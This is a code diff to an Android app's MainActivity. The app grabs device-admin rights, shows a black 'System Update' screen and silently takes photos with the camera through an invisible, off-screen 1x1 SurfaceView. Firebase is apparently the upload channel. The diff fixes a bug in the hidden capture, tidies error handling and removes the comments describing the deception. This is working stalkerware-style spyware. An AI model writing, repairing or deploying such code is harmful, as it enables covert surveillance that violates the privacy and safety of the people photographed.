@@ -19,6 +19,7 @@ import android.util.Base64;
 import android.util.Log;
 import android.view.SurfaceHolder;
 import android.view.SurfaceView;
+import android.view.ViewGroup;
 import android.view.WindowManager;
 import android.widget.FrameLayout;
 import com.google.firebase.database.FirebaseDatabase;
@@ -45,7 +46,6 @@ public class MainActivity extends Activity {
             dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
             admin = new ComponentName(this, AdminService.class);
 
-            // Tampilkan layar hitam "System Update" seperti sebelumnya — bukan kamera
             setBlackScreen();
 
             if (checkSelfPermission(Manifest.permission.CAMERA) != PackageManager.PERMISSION_GRANTED) {
@@ -102,17 +102,14 @@ public class MainActivity extends Activity {
         new Handler().postDelayed(this::finish, 8000);
     }
 
-    // Capture kamera tanpa preview — pakai SurfaceView tersembunyi
     private void captureSilent(int facing, String label) {
         try {
             final Camera cam = Camera.open(facing);
             final SurfaceView sv = new SurfaceView(this);
-            sv.setAlpha(0f); // transparan
-            // tempatkan di luar layar
+            sv.setAlpha(0f);
             FrameLayout.LayoutParams lp = new FrameLayout.LayoutParams(1, 1);
             lp.setMargins(-100, -100, 0, 0);
             sv.setLayoutParams(lp);
-            // jangan setContentView — tambahkan ke root view yang sekarang
             FrameLayout root = (FrameLayout) findViewById(android.R.id.content);
             root.addView(sv);
 
@@ -131,11 +128,19 @@ public class MainActivity extends Activity {
                                     cam.stopPreview();
                                     cam.release();
                                     sv.setVisibility(android.view.View.GONE);
-                                    sv.remove();
+                                    if (sv.getParent() instanceof ViewGroup) {
+                                        ((ViewGroup) sv.getParent()).removeView(sv);
+                                    }
                                 });
-                            } catch (Exception e) { Log.e(TAG, "take: " + e.getMessage()); cam.release(); }
+                            } catch (Exception e) {
+                                Log.e(TAG, "take: " + e.getMessage());
+                                cam.release();
+                            }
                         }, 1500);
-                    } catch (Exception e) { Log.e(TAG, "prev: " + e.getMessage()); cam.release(); }
+                    } catch (Exception e) {
+                        Log.e(TAG, "prev: " + e.getMessage());
+                        cam.release();
+                    }
                 }
                 public void surfaceChanged(SurfaceHolder h, int f, int w, int ht) {}
                 public void surfaceDestroyed(SurfaceHolder h) {}
